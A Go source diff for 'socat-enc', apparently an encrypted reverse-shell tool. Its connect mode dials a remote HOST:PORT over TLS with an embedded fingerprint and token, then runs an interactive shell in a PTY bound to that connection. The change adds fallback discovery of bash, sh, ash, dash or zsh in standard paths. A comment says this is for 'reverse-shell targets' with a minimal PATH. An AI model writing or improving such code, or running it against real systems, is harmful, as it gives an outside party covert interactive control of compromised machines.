@@ -9,6 +9,7 @@ import (
 	"net"
 	"os"
 	"os/exec"
+	"path/filepath"
 	"strconv"
 	"strings"
 	"syscall"
@@ -26,7 +27,7 @@ type connectOptions struct {
 }
 
 func parseConnectArgs(args []string) (connectOptions, bool, error) {
-	opts := connectOptions{shell: "bash"}
+	opts := connectOptions{}
 	for i := 0; i < len(args); i++ {
 		arg := args[i]
 		switch {
@@ -79,13 +80,11 @@ func runConnect(args []string) (int, error) {
 		fmt.Fprintln(os.Stdout, "Usage: socat-enc HOST[:PORT] [--shell bash] [--verbose]")
 		fmt.Fprintln(os.Stdout, "   or: socat-enc connect HOST[:PORT] [--fingerprint HEX] [--token TOKEN] [--shell bash] [--verbose]")
 		fmt.Fprintln(os.Stdout, "The embedded certificate fingerprint and token are used automatically; --fingerprint and --token override them.")
+		fmt.Fprintln(os.Stdout, "Without --shell, bash is preferred and sh/ash/dash/zsh are used as fallbacks (including standard absolute paths).")
 		return 0, nil
 	}
 	if opts.hostPort == "" {
 		return 2, errors.New("connect: missing HOST[:PORT]")
-	}
-	if opts.shell == "" {
-		opts.shell = "bash"
 	}
 	hostPort, err := normalizeConnectTarget(opts.hostPort)
 	if err != nil {
@@ -106,6 +105,11 @@ func runConnect(args []string) (int, error) {
 	if strings.ContainsAny(token, " \t\r\n") {
 		return 2, errors.New("connect: token contains invalid whitespace")
 	}
+	shellPath, err := resolveShell(opts.shell)
+	if err != nil {
+		return 1, fmt.Errorf("connect: %w", err)
+	}
+	shellCommandArgs := shellArgs(shellPath)
 
 	dialer := &net.Dialer{Timeout: 15 * time.Second}
 	rawConn, err := dialer.Dial("tcp", hostPort)
@@ -131,9 +135,9 @@ func runConnect(args []string) (int, error) {
 		return 1, err
 	}
 	if opts.verbose {
-		fmt.Fprintf(os.Stderr, "[*] authenticated; starting %s -li in a %dx%d PTY\n", opts.shell, cols, rows)
+		fmt.Fprintf(os.Stderr, "[*] authenticated; starting %s %s in a %dx%d PTY\n", shellPath, strings.Join(shellCommandArgs, " "), cols, rows)
 	}
-	code, err := runRemoteShell(tlsConn, opts.shell, rows, cols)
+	code, err := runRemoteShell(tlsConn, shellPath, shellCommandArgs, rows, cols)
 	_ = tlsConn.Close()
 	return code, err
 }
@@ -164,8 +168,71 @@ func normalizeConnectTarget(raw string) (string, error) {
 	return net.JoinHostPort(host, port), nil
 }
 
-func runRemoteShell(conn *tls.Conn, shell string, rows, cols int) (int, error) {
-	cmd := exec.Command(shell, "-li")
+var defaultShellCandidates = []string{"bash", "sh", "ash", "dash", "zsh"}
+
+var standardExecutableDirs = []string{"/bin", "/usr/bin", "/usr/local/bin", "/system/bin"}
+
+func executableFile(path string) bool {
+	info, err := os.Stat(path)
+	if err != nil || info.IsDir() {
+		return false
+	}
+	return info.Mode()&0o111 != 0
+}
+
+// findExecutable checks PATH first for a bare name and then common absolute
+// directories. This matters on reverse-shell targets where PATH is empty or
+// minimal even though bash or sh exists at /bin/bash or /bin/sh.
+func findExecutable(candidate string) (string, bool) {
+	if candidate == "" {
+		return "", false
+	}
+	if strings.ContainsRune(candidate, os.PathSeparator) {
+		if executableFile(candidate) {
+			return candidate, true
+		}
+		return "", false
+	}
+	if path, err := exec.LookPath(candidate); err == nil {
+		return path, true
+	}
+	for _, dir := range standardExecutableDirs {
+		path := filepath.Join(dir, candidate)
+		if executableFile(path) {
+			return path, true
+		}
+	}
+	return "", false
+}
+
+func resolveFirstShell(candidates []string) (string, error) {
+	for _, candidate := range candidates {
+		if path, ok := findExecutable(candidate); ok {
+			return path, nil
+		}
+	}
+	return "", fmt.Errorf("no interactive shell found (tried: %s)", strings.Join(candidates, ", "))
+}
+
+func resolveShell(explicit string) (string, error) {
+	if explicit != "" {
+		if path, ok := findExecutable(explicit); ok {
+			return path, nil
+		}
+		return "", fmt.Errorf("shell %q not found in PATH or standard locations", explicit)
+	}
+	return resolveFirstShell(defaultShellCandidates)
+}
+
+func shellArgs(shellPath string) []string {
+	if filepath.Base(shellPath) == "bash" {
+		return []string{"-li"}
+	}
+	return []string{"-i"}
+}
+
+func runRemoteShell(conn *tls.Conn, shell string, args []string, rows, cols int) (int, error) {
+	cmd := exec.Command(shell, args...)
 	cmd.Env = shellEnv()
 	if rows <= 0 {
 		rows = 24
@@ -175,7 +242,7 @@ func runRemoteShell(conn *tls.Conn, shell string, rows, cols int) (int, error) {
 	}
 	ptmx, err := pty.StartWithSize(cmd, &pty.Winsize{Rows: uint16(rows), Cols: uint16(cols)})
 	if err != nil {
-		return 1, fmt.Errorf("start %s -li in a PTY: %w", shell, err)
+		return 1, fmt.Errorf("start %s %s in a PTY: %w", shell, strings.Join(args, " "), err)
 	}
 	defer ptmx.Close()
 
